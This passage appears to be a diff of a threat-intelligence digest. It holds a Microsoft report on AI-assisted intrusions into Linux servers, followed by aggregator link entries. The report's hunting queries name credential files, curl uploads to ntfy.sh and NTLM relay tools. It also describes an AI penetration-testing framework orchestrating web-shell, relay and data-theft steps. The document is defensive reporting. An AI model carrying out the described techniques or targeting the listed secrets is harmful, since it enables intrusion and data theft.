-Microsoft Defender for Endpoint generated relevant alerts during stages of the activity, with detection timing and coverage varying by incident. Organizations should contain suspicious application-origin shell activity promptly, rotate exposed credentials and tokens, and review downstream databases, identity systems, and altered application state. Validated Microsoft Defender XDR detections, indicators, and advanced hunting queries in this post can support investigation and response across the eight intrusions identified.
-
-Inside the CyberStrikeAI-linked ISP intrusion
-
-In the ISP intrusion, familiar techniques were combined within a short, observed time window.
-
-Through a custom PHP application, the operation inspected an initial Linux server, recovered database access material, and began querying subscriber records within minutes of the first command. It then uploaded PHP shells to several peer servers, deployed native executables, and established internal relay paths after direct outbound attempts failed.
-
-All of this happened within a few hours, from the first recovered console contact to containment. Much of the activity ran in parallel, with data collection, peer expansion, and relay setup overlapping rather than following one another. These timings cover observed activity only, not any preparation before the first event.
-
-Evidence linking the operation to CyberStrikeAI
-
-CyberStrikeAI is an AI-native platform built for authorized penetration testing. It can be self-hosted, and an operator interacts with it through a web console. Its public documentation describes agent planning and tool execution, multi-agent workflows, web-shell management, and command-and-control functions. Together, these capabilities can connect application access, command execution, and follow-on tasks in one workflow, rather than only generating scripts for a person to run.
-
-In the ISP intrusion, compromised hosts communicated with 2[.]26[.]80[.]51. When Microsoft analyzed the incident, the web interface at this address and its associated domain, internet-money[.]xyz, was a CyberStrikeAI console. This links the operation to a threat actor–controlled CyberStrikeAI instance, though it doesn’t show how each action was performed or how work was divided between the operator and AI capabilities.
-
-Within the past month, the operator replaced the CyberStrikeAI console on the same infrastructure with a modified version of ARTEX, rebranded as “Hounded.” Because ARTEX has been used by multiple unrelated actors, this change does not by itself link the operation to previously reported ARTEX activity.
-
-How the operation unfolded
-
-Our analysis shows a repeated sequence in which the operation changed an account, service name, parser, packet setting, port, upload target, or route after receiving a result. Microsoft assesses that AI-assisted orchestration could have reduced the time required to perform this iteration.
-
-Figure 1. Selected phases in observed order. Results and failures repeatedly informed the next action.
-
-The agentic loop: persistent objectives, changing methods
-
-The operation rarely treated a failed step as the end of a task. Table 1 organizes the evidence by objective rather than by server, preserving the behavioral pattern without repeating every intermediate check.
-
-Table 1. Persistent objectives and the observed sequences behind them in the ISP intrusion
-
-Objective
-
-Observed behavior
-
-Database access
-
-Our analysis shows repeated changes to accounts, service names, and routing configuration after failed logins, along with connection tracing and comparison of directory diagnostics. Microsoft assesses that AI-assisted orchestration may have reduced the time required for this iteration.
-
-Data collection
-
-The operation moved from configuration and schema reads to record counts and samples, then joined subscriber details across service records and resolved address references into readable locations. The sequence shows progression from understanding the application to targeted collection.
-
-Internal discovery
-
-The operation replaced a parser to handle case, spacing, and multiple addresses, probed the resulting host list, reused results from another foothold, and queried database roles, privileges, and runtime capabilities. Evidence shows repair and reuse of discovery results across tasks, but not whether a person or model selected each change.
-
-Tool development
-
-The operation checked runtime restrictions and available libraries, revised a database probe’s packet handling, timeout, and output limits, and tested a custom network-management client against a simulated local reply. It also created helpers to shorten diagnostics, format query results, and change remote-command request encoding.
-
-Lateral expansion
-
-By reading initial server’s application configurations and sending test requests to connected web endpoints, an upload handler was identified and then used to upload PHP shells to peer systems. The operation reused this discovered path on multiple servers while data collection activity was ongoing.
-
-Communications routing
-
-After direct connections failed, the operation identified a peer with different reachability, configured and tested relays, and pointed native payloads at local listeners that could carry traffic onward.
-
-Enterprise-data access within minutes
-
-Our analysis identified that the first commands on the initial server established the host context, account, kernel, PHP restrictions, and relevant application files. The activity then focused on application components that handled database access rather than broad host discovery.
-
-The operation read security configuration, routines used to decode stored credentials, and database connection settings. Shortly afterward, it called the application’s own database helper with recovered credentials and a service identifier and ran SQL. The credentials came from application configuration, and the application’s own code path was used to reach a database on another host.
-
-Within minutes of the first recovered command, the operation queried subscriber records containing telephone numbers, account identifiers, names, addresses, connection locations, and network identifiers associated with subscriber equipment. It then checked populated fields and joined subscriber, service, and device records into compact output.
-
-Rapid collection, peer expansion, and adaptive communications
-
-After gaining command execution through the custom PHP application, the operation rapidly shifted to application-focused discovery, recovered database access material, and queried subscriber records within about seven minutes of the first recovered command. In parallel, it inspected a peer application’s upload handler and reused the discovered path to place PHP shells on three peer servers within 13 minutes. Activity across the initial and peer servers then covered database access, login testing, internal discovery, and tooling, showing that collection and lateral expansion overlapped rather than proceeding as separate stages.
-
-The operation also built and modified tooling around the environment. It checked runtime restrictions and available libraries, created discovery helpers, revised a database probe’s packet handling and output limits, and tested a custom network-management client against a simulated response. Native executables were staged on peer servers and launched shortly after related requests. Parameters, credentials, and routes were repeatedly adjusted following results or failures, which Microsoft assesses AI-assisted orchestration could have accelerated.
-
-Figure 2. The script probes Oracle listeners for version information; its on-the-fly revision adjusts the packet offset from 26 to 28 bytes and the timeout from 6 to 8 seconds, likely to fix request formatting and improve response reliability
-
-When two peers could not connect directly to an external destination, the operation configured another peer with working connectivity as an internal relay and redirected the affected hosts through it within minutes. Native executables contacted local listeners rather than public addresses, meaning hunts limited to binaries making direct internet connections could miss the activity. The operation diagnosed a blocked connection and rerouted around it within minutes. Because the blocker could not have been anticipated or scripted in advance, the speed at which the operation diagnosed it and built a workaround strongly suggests AI-assisted orchestration.
-
-Figure 3: Network evidence with distinct transport states. Requests, failures, accepted transport, configured forwarding.
-
-Fast and adaptive, but not uniformly disciplined
-
-The operation adapted effectively at the task level, but the observed activity was not consistently economical. We observed repeated host-identification checks, similar discovery across multiple machines, overlapping relay configurations, continued probing after workable paths had been established, and multiple listeners directed toward the same external destination. At the same time, coordinated deployment across peer servers and a working internal relay show that activity could be organized across hosts.
-
-The combination of rapid adaptation and duplicated effort produced a larger behavioural footprint. Microsoft assesses that AI-assisted orchestration may have reduced the time required to adjust parameters, credentials, tools, and routes in response to results, but the telemetry does not explain why some checks and infrastructure were duplicated.
-
-Similar operating patterns in seven other intrusions
-
-The ISP intrusion is the anchor case because Microsoft linked infrastructure in that operation to a CyberStrikeAI instance. Microsoft has observed similar activity elsewhere, and this section highlights seven intrusions that were likely also driven by AI-enabled offensive tooling and share a common task-ID naming pattern and similar shell command patterns as the ISP intrusion. They also show application-origin execution, rapid use of recovered credentials, task-specific tooling, and changes in method after failed results. Microsoft could not link them to a known AI console or framework or determine whether a single operator was involved. The incidents affected different technology stacks and produced different business consequences. These are not confirmed CyberStrikeAI operations or one campaign.
-
-Together, these cases show the range of compromises possible across different Linux environments, and how quickly an operation using AI-enabled tooling can move from one application to identity systems and business data, adapting when a step fails.
-
-Table 2. Summary of seven additional AI-assisted intrusions.
-
-Domain / platform
-
-What happened and why the pattern is relevant
-
-Government organization / enterprise application and identity infrastructure
-
-WebLogic-origin command execution was followed by remote-administration and authentication-relay activity. A successful network-logon event was recorded from the relay host using a domain-controller machine account. The progression from application access toward identity infrastructure shows the operation changing methods while maintaining its broader access objective. The recorded logon does not establish certificate issuance, certificate use, or domain takeover.
-
-Retail organization / integration and enterprise-resource-planning systems
-
-Related activity across two Talend integration servers included a dense burst of credential and configuration commands, gift-card data queries, access to a resource-planning host, and output directed to public webhook or notification services. The movement among identity discovery, business-data access, enterprise applications, and output handling within related observed windows shows several objectives pursued in close succession.
-
-Telecommunications and payments provider / web applications and databases
-
-Successive corrected variants of a custom database client appeared while nodeJS application-based command execution continued. The activity also included repeated scheduled-task changes, a detached agent, an interactive reverse shell, and reads of application, database, orchestration, and privileged-user credential material. The write-test-repair sequence shows rapid iteration around a persistent objective, a type of work that Microsoft assesses AI assistance could accelerate.
-
-National Rail Transport Provider
-
-Shell access on compromised content-management servers was used to collect application configurations, cryptographic keys, and local credential data; execute commands on additional hosts through authenticated application interfaces; request cloud-role and directory-service credentials; test database authentication; attempt retrieval of cached application credentials and authorization tokens; and probe booking and travel services. The sequence supports an effort to extend access from the content-management environment into identity infrastructure and connected business systems.
-
-Business school / content-management and database applications
-
-Existing PHP-based execution was used to enumerate application, database, SAML, and local service configuration; search for credentials, sessions, keys, and certificates; redirect background-search results into an upload directory; test additional web-accessible paths; and assess privilege and persistence opportunities. Analysis of the PHP scripts found functionality for changing a website administrator account, modifying executable snippet and option state, removing selected artifacts, and invalidating sessions under specified conditions. The repeated probe, inspect, revise, and verify cycle is relevant.
-
-University / web application and identity material
-
-The activity accessed credential files, sessions, keys, and certificates, placed implants in multiple upload locations, and performed a rapid burst of privilege and configuration checks during a brief observed window. The concentration of collection, additional execution paths, and privilege assessment shows several operational objectives pursued within the same incident window.
-
-Shared hosting provider / hosting backups and application response path
-
-Selected password, authentication, and signing-key material was extracted from hosting backups and streamed through an existing application path without separate staging. The method combined selective collection with the compromised application’s normal response path, reducing the need for a separate archive or transfer mechanism.
-
-Across the seven pattern-comparison cases, we observed application-origin execution, rapid action on recovered credentials, changes in method after partial results, task-specific tooling, and activity spanning multiple systems or objectives. Microsoft assesses that AI-assisted orchestration could reduce the time required to interpret results, repair tooling, switch methods, or sustain overlapping tasks. These similarities establish breadth of operating pattern, not common attribution, or a single campaign.
-
-Why it matters
-
-Attack stages no longer arrive one at a time
-
-The techniques were largely familiar: application-origin shell execution, credential and configuration access, database queries, internal discovery, remote administration, scheduled-task changes, and relays. What changed was the tempo. Parameters, accounts, tools, and routes were repeatedly adjusted after results or failures, while collection, peer expansion, tooling, and communications activity sometimes occupied overlapping observed windows.
-
-Microsoft assesses that AI-assisted orchestration could shorten these feedback cycles and help sustain concurrent workstreams, although the sequence does not show that AI caused every timing pattern or selected every action.
-
-A failed step therefore cannot be treated as a pause, and an early alert cannot be scoped only to the first completed tactic. Rejected credentials, blocked connections, incomplete output, or tool errors may be followed by another method while other activity continues. Defenders should treat discovery, credential access, movement, collection, and communications as potentially overlapping until telemetry shows otherwise.
-
-Speed does not mean invisibility
-
-Rapid activity still creates observable signals. Application and service processes launch interpreters and utilities, sensitive files and records are accessed, internal probes and connections multiply, listeners and scheduled tasks change, and output appears in application-controlled locations. Repetition, repair, and failed attempts create additional signals.
-
-Defenders should prioritize combinations such as application-origin execution plus credential access, rapid command variation, internal probing, or application-state changes across related systems. AI assistance may compress the response window, but the activity still creates detection opportunities.
-
-Mitigation and protection guidance
-
-Application compromise can extend beyond the affected host through readable credentials, tokens, sessions, signing material, trusted network paths, and access to downstream databases, identity systems, and business applications.
-
-Because discovery, credential access, movement, collection, and communications may overlap, response should run in parallel: contain affected hosts while rotating exposed secrets, reviewing downstream systems, preserving evidence, and assessing persistence and altered application state. Detection and response should focus on suspicious behavior without waiting for proof of AI involvement.
-
-Reduce application exposure. Inventory and patch internet-facing applications and their dependencies. Restrict administrative interfaces to trusted management networks, remove features that don’t need to be reachable from the internet, and block unauthorized file uploads and code changes. Where the application allows it, disable PHP functions that can run shell commands.
-
-Limit privileges and downstream trust. Run applications under least-privileged service accounts. Limit their access to sensitive files, databases, identity systems and business applications. Allow database listeners to accept connections only from the application hosts and accounts that need them.
-
-Protect credentials, keys, and sessions. Keep database passwords and other secrets out of configuration files, shell histories and backups that the application account can read; use a secrets manager or vault where possible. Use key-based SSH authentication, disable password logins, and monitor changes to authorized_keys, sudoers and crontab. After a compromise, rotate database and service credentials, replace SSH keys, and revoke affected tokens and sessions. If exposed credentials are also used for single sign-on or directory accounts, review their sign-in activity and reset them. Removing a shell does not invalidate access material that was already exposed.
-
-Constrain and monitor network paths. Allow only required connections between application servers and other systems and restrict outbound traffic to approved destinations. Blocking direct egress is not enough on its own: alert when a server starts forwarding traffic for its peers, opens unexpected listeners or rapidly probes the internal network.
-
-Watch for adaptive, high-tempo behavior. Agentic frameworks typically send many varied requests in a short time, retry variations of the same technique, and move to next-stage actions at machine speed
-
-On application servers, look for bursts of distinct commands, retries of a failed step with small changes, and routes reconfigured after connection failures. Default user agents from tools such as curl, wget or Python HTTP clients can help surface this activity, although an adaptive operator can change them quickly
-
-Investigate related activity across systems. Maintain endpoint protection and telemetry on application servers, using the capabilities each platform supports. When an alert fires on an application server, review the full incident in Microsoft Defender XDR and check related hosts, including other servers reachable from the same application. Look for credential searches, internal probing, new listeners or scheduled-task changes. Activity in this case overlapped across tactics and hosts, so the first alert may not reflect the earliest or most significant activity.
-
-Use deception to expose iteration. Honeypots, decoy credentials and decoy hosts can draw an operation away from real assets and produce high-confidence detections. Tarpits slow it down, and “fake wins” can convince it that its objective is complete. Microsoft Sentinel Deception can support this approach.
-
-Contain, investigate, and recover in parallel. Contain affected hosts while you preserve evidence, rotate secrets and review downstream database and identity access. To confirm recovery, check upload directories, deployed code, scheduled tasks, authorized keys, stored snippets, plugin settings, account changes, listeners and background processes. Deleting one shell or script does not establish recovery.
-
-For additional information on the evolution of threat actors’ use of AI-tools please see Microsoft’s recent blogs: AI-driven, large-scale nation-state campaign using ARTEX enables supply chain compromise, Threat actors use agentic AI tooling to find and abuse exposed secrets and ARTEX abuse expands as cybercriminals target financial sector.
-
-Microsoft Defender XDR detections
-
-Detections fired across these intrusions; coverage varied, and several first alerts arrived after the operation had started.
-
-Microsoft Defender for Endpoint
-
-Table 3. Microsoft Defender for Endpoint alerts observed in these intrusions
-
-Tactic
-
-Observed activity
-
-Microsoft Defender coverage
-
-Initial access, execution
-
-Shells spawned by PHP-FPM, PHP-CGI, WebLogic, Talend, and Next.js
-
-Potential automated attack activity; Suspicious shell execution from PHP application; Suspicious process executed by a network service; Possible Web Server compromise activity; Suspicious processes indicative of a web shell
-
-Execution
-
-Labelled and piped command batches; encoded command lines
-
-Suspicious piped command launched; Obfuscated command line was launched; Potential human-operated malicious activity
-
-Credential access
-
-Searches of configuration, key, session, and backup files
-
-Enumeration of files with sensitive data; Suspicious access of sensitive files
-
-Privilege escalation
-
-sudo, pkexec, SUID, and sudoedit probes
-
-Elevation of privilege exploit of known vulnerability
-
-Persistence
-
-authorized_keys changes, crontab writes, beacon scripts
-
-SSH key addition; Executable permission added to file or directory
-
-Command and control
-
-Reverse connection tests, internal relays, file-queue command runners
-
-Possible reverse shell; Suspicious file or content ingress
-
-Exfiltration
-
-File posts to webhook and notification services
-
-Remote exfiltration activity
-
-Defense evasion
-
-Selective deletion of helpers and artifacts
-
-Suspicious path deletion
-
-Microsoft Security Copilot
-
-Security Copilot customers can use the standalone experience to create their own prompts or run prebuilt promptbooks to streamline incident response and investigation tasks related to this activity:
-
-Incident investigation: Use the Microsoft Defender XDR or Microsoft Sentinel incident investigation promptbook to summarize a related incident. Follow up with custom prompts to build a timeline of application-origin shell execution, credential searches, parallel activity across hosts, tool repair, and relay construction, distinguishing observed actions from unconfirmed outcomes.
-
-Microsoft User analysis: Investigate identified user accounts whose credentials or shell histories may have been exposed on compromised application servers. Review available sign-in, authentication, device, and detection information for suspicious follow-on activity.
-
-Promptbooks require the relevant plugins, permissions, and data access. Microsoft User analysis focuses on user accounts; use custom prompts and available identity data to investigate service principals or other non-user identities separately. Review and verify generated findings before taking response actions.
-
-Advanced hunting queries
-
-Microsoft Defender XDR customers can run the following queries to find related activity. Tune thresholds and runtime names to the environment.
-
-Application runtimes spawning labelled shell batches
-
-Look for application runtimes spawning shells with labelled command batches, with at least five matching batches per host and initiating runtime in a 15-minute window.
-
-let runtimes = dynamic(["java", "node", "httpd", "apache2", "nginx"]); DeviceProcessEvents | where FileName in~ ("sh", "bash", "dash", "zsh") | where InitiatingProcessFileName startswith "php" or InitiatingProcessFileName in~ (runtimes) or InitiatingProcessParentFileName startswith "php" or InitiatingProcessParentFileName in~ (runtimes) | where ProcessCommandLine matches regex @"echo\s+['""]?(===|###|---)" | summarize Batches = count(), DistinctCommands = dcount(ProcessCommandLine), FirstSeen = min(Timestamp), LastSeen = max(Timestamp) by DeviceId, DeviceName, InitiatingProcessFileName, bin(Timestamp, 15m) | where Batches >= 5 | order by Batches desc
-
-Bursts of distinct commands from an application runtime
-
-Look for bursts of at least 20 distinct command lines per host in a one-minute window where PHP, Java, or Node.js appears as the initiating process or its parent.
-
-DeviceProcessEvents | where InitiatingProcessFileName startswith "php" or InitiatingProcessFileName in~ ("java", "node") or InitiatingProcessParentFileName startswith "php" or InitiatingProcessParentFileName in~ ("java", "node") | summarize DistinctCommands = dcount(ProcessCommandLine), Events = count() by DeviceId, DeviceName, bin(Timestamp, 1m) | where DistinctCommands >= 20 | order by DistinctCommands desc
-
-Credential and key file targeting from an application context
-
-Look for command lines referencing credential, configuration, or key files alongside file-reading or search utilities, initiated by PHP, Java, Node.js, sh, or bash.
-
-DeviceProcessEvents | where InitiatingProcessFileName startswith "php" or InitiatingProcessFileName in~ ("java", "node", "sh", "bash") | where ProcessCommandLine has_any (".env", "db.inc", "credentials.php", "wp-config.php", "SerializedSystemIni.dat", "authorized_keys", "id_rsa", ".netrc", "DB_PASSWORD", "mysql.sql-auth.json", "proftpdpasswd") | where ProcessCommandLine has_any ("cat ", "grep ", "find ", "head ", "tar ") | project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, ProcessCommandLine
-
-Public webhook and notification services used from servers
-
-Look for curl activity on Linux devices targeting ntfy[.]sh with command lines that specify a file upload using –data-binary @.
-
-DeviceNetworkEvents | where RemoteUrl contains "ntfy.sh" | where InitiatingProcessFileName =~ "curl" | where InitiatingProcessCommandLine contains "--data-binary @" | join kind=leftsemi (DeviceInfo | where OSPlatform == "Linux" | distinct DeviceId) on DeviceId | project Timestamp, DeviceName, RemoteUrl, RemoteIP, RemotePort, InitiatingProcessFileName, InitiatingProcessCommandLine
-
-NTLM relay and coercion tooling on Linux
-
-Look for process command lines referencing NTLM relay, authentication-coercion, or AD CS tooling and endpoints
-
-DeviceProcessEvents | where ProcessCommandLine has_any ("ntlmrelayx", "printerbug", "petitpotam", "certfnsh.asp", "--adcs", "certipy") | project Timestamp, DeviceName, AccountName, ProcessCommandLine, InitiatingProcessCommandLine
-
-MITRE ATT&CK techniques observed
-
-This threat has exhibited use of the following attack techniques. For standard industry documentation about these techniques, refer to the MITRE ATT&CK framework.
-
-Initial access
-
-T1190 Exploit Public-Facing Application | PHP, WebLogic, Talend, and Next.js application execution paths
-
-Execution
-
-T1059.004 Unix Shell | Labelled shell batches spawned by application runtimes
-
-Persistence
-
-T1505.003 Web Shell | PHP shells on peers, JSP command endpoints, and zz-prefixed PHP implants
-
-T1098.004 SSH Authorized Keys | authorized_keys changes on integration and application servers
-
-T1053.003 Cron | Crontab changes on integration and application servers
-
-Privilege escalation
-
-T1548.003 Sudo and Sudo Caching | sudo -n -l and sudoedit probes
-
-T1068 Exploitation for Privilege Escalation | pkexec and SUID checks
-
-Defense evasion
-
-T1070.004 File Deletion | Selective artifact cleanup
-
-T1518.001 Security Software Discovery | Searches for EDR and antivirus processes
-
-Credential access
-
-T1552.001 Credentials in Files | Configuration and backup archive targeting
-
-T1552.004 Private Keys | Key-file targeting
-
-T1003.008 /etc/passwd and /etc/shadow | Password and shadow-file targeting
-
-T1187 Forced Authentication | printerbug coercion
-
-T1557.001 LLMNR/NBT-NS Poisoning and SMB Relay | ntlmrelayx relay activity targeting AD CS
-
-T1649 Steal or Forge Authentication Certificates | AD CS targeting with the DomainController template
-
-Discovery
-
-T1082 System Information Discovery | Host enumeration
-
-T1083 File and Directory Discovery | File enumeration
-
-T1046 Network Service Discovery | Internal service enumeration
-
-Lateral movement
-
-T1021.004 SSH | SSH between Linux workloads
-
-T1570 Lateral Tool Transfer | PHP uploads to peer servers
-
-Collection
-
-T1005 Data from Local System | Local-system data collection
-
-T1213 Data from Information Repositories | Subscriber, website platform, and gift-card API queries
-
-Command and control
-
-T1090.001 Internal Proxy | Internal relay activity
-
-T1105 Ingress Tool Transfer | Native payload staging and file-queue or named-pipe command runners
-
-Exfiltration
-
-T1041 Exfiltration Over C2 Channel | Output returned through HTTP responses
-
-T1567.004 Exfiltration Over Webhook | Posts to webhook and notification services
-
-Indicators of compromise (IOCs): ISP anchor case
-
-Indicators describe this case, not permanent ownership or reputation. Network addresses remain defanged. Organization-specific application names, paths, account names, database identifiers, private addresses, secrets, and subscriber information are omitted.
-
-Table 5. Infrastructure and investigation pivots
-
-Indicator
-
-Type
-
-Description
-
-2[.]26[.]80[.]51
-
-IP address
-
-Incident console contact; Microsoft identifies active CyberStrikeAI infrastructure.
-
-internet-money[.]xyz
-
-Domain
-
-Domain associated with the console IP by Microsoft.
-
-78[.]47[.]123[.]137
-
-IP address
-
-Executable-download requests, connectivity tests, and configured relay destination.
-
-9c70b61a4c0da2dd6d8c998a52c7b60c9d4005e2e36e658e94af9f18fb4f13f1
-
-SHA-256
-
-PHP web shell.
-
-References
-
-AI-driven, large-scale nation-state campaign using ARTEX enables supply chain compromise | Microsoft Security Blog (accessed 2026-11-05)
-
-Threat actors use agentic AI tooling to find and abuse exposed secrets | Microsoft Security Blog (accessed 2026-11-09)
-
-ARTEX abuse expands as cybercriminals target financial sector | Microsoft Security Blog (accessed 2026-11-09)
-
-CyberStrikeAI project documentation | CyberStrikeAI,(accessed 2026-11-05)
-
-Microsoft is named a Leader in the 2026 Gartner® Magic Quadrant™ for Endpoint Protection | Microsoft Security Blog (accessed 2026-12-01)
-
-Microsoft named a Leader in the 2026 Gartner® Magic Quadrant™ for SIEM | Microsoft Security Blog (accessed 2026-12-01)
-
-Learn more
-
-For the latest security research from the Microsoft Threat Intelligence community, check out the Microsoft Threat Intelligence Blog.
-
-To get notified about new publications and to join discussions on social media, follow us on LinkedIn, X (formerly Twitter), and Bluesky.
-
-To hear stories and insights from the Microsoft Threat Intelligence community about the ever-evolving threat landscape, listen to the Microsoft Threat Intelligence podcast.
-
-Review our documentation to learn more about our real-time protection capabilities and see how to enable them within your organization.
-
-Learn how Microsoft is reimagining the SOC for the agentic era with ISOC in Microsoft Defender
-
-Learn more about securing Copilot Studio agents with Microsoft Defender
-
-Evaluate your AI readiness with our latest Zero Trust for AI workshop.
-
-Microsoft 365 Copilot AI security documentation
-
-How Microsoft discovers and mitigates evolving attacks against AI guardrails
-
-Prompt injection protection in Microsoft Defender for Office 365 – official documentation of the prompt injection protection in Microsoft Defender for Office 365.
-
-How Microsoft discovers and mitigates evolving attacks against AI guardrails | Microsoft Security Blog
-
-Manipulating AI memory for profit: The rise of AI Recommendation Poisoning | Microsoft Security Blog – a related example of an AI-era technique observed in email traffic
-
-Defending the inbox against prompt injection attacks | Microsoft Defender for Office 365 Blog – feature announcement introducing prompt injection protection in Microsoft Defender for Office 365.
-
-The post Threat actors use AI-assisted framework to target Linux systems appeared first on Microsoft Security Blog.
 
 ### [Incident Response at a Tipping Point: Why Agentic Attacks Demand Faster Decisions](https://unit42.paloaltonetworks.com/incident-response-tipping-point/)
 2026-12-01 · Palo Alto Unit 42 · Palo Alto Networks
@@ -35643,6 +35887,10 @@ Triada detection in Kaspersky Scan Engine
 2026-11-25 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
+### [Fake Minecraft Mod Steals Players' Session Tokens and Deploys Python Infostealer](https://news.google.com/rss/articles/CBMiYEFVX3lxTE12ZzcyZnJrbG9aei1YcEl6YU9NMkZKVXRoOC1ZQkFDTjQ0S0hvSHJ2Qy00cE5WWDRieEUyaEc1VFVZZ25qYXFSYlRnMW11SkRnUmZvMFNTbGpfTmJPeXU1MdIBZkFVX3lxTE5aUDlfeWZWV3NoV0hoemEwal95OGMzVFlFWjFkbjRHWjBTbGkzMXRSTzRpWVJET1J5My04NlVldEdDVzFRQkpzZV91dDZiMk9oR1l0U3A0b1ZXQUE5cUp4NWNhbUJRZw?oc=5)
+2026-11-25 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
 ### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
 2026-11-25 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
@@ -37256,10 +37504,6 @@ Who controls the tools our agents connect to? Who is the publisher and where doe
 Can we verify the code those tools run? Does it match the publisher’s claims?
 
 Will we know when that code changes? Can you see changes to a tool that runs on someone else’s infrastructure?
-
-### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
-2026-11-24 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
 
 ### [Report: Deloitte finds manufacturing expanded in 2026 despite supply chain uncertainties](https://news.google.com/rss/articles/CBMi3gFBVV95cUxNWmI0b3QxYjZlMGtXRWRQTGdHR1lLT29FNkE5UHNzRVVWbTMydVhyaDdjSXdXMllLaTI4VG1rRGJqWVpjNm9kalhHdVpzWlVpbHcxTUNlZFY2NnF0aXRnc0pWQ2NWOWFaY2lpNVhvTmxPNWlocEJsVHJZamxWV2N4RGpwS3NoaWJJUjBfTTFuTUFKaEpyaFgwbXQ3eDlBT3pFb0hfel90aVBMOGhOLXgxM1hsdzZOd2Y0bUxGNFN2WmpBREZLbHFZbW5FOWdDalZZcTV5ejdQT2VSbDVZenc?oc=5)
 2026-11-24 · Google News: Deloitte · Secureworks
@@ -41865,10 +42109,6 @@ Evidence: aggregator · single source · no text
 2026-11-19 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
-### [Visa Cyberattack Raises Banking Security Alarm](https://news.google.com/rss/articles/CBMiggFBVV95cUxQXzRVRUhqdVZ6d3oyMUo2QkNjbUVsX3Y5cl9RSnJWZGRPZkxrOW5nUnRlVmw3N0xSRERpenl6VXRPRmstRVMzOXotWUM1SEtiOWF1M0QwM05Ed1J6VnVGNEJWa3NkT1M1NkszbUVReEdNMG5ZTUx4M3Y5TU5hX3Y4VWpR?oc=5)
-2026-11-19 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
-
 ### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
@@ -41877,15 +42117,19 @@ Evidence: aggregator · aggregator only · no text
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
+### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
 ### [KPMG Canada Breach: 0 Client Counts, 1 Statement](https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
+### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
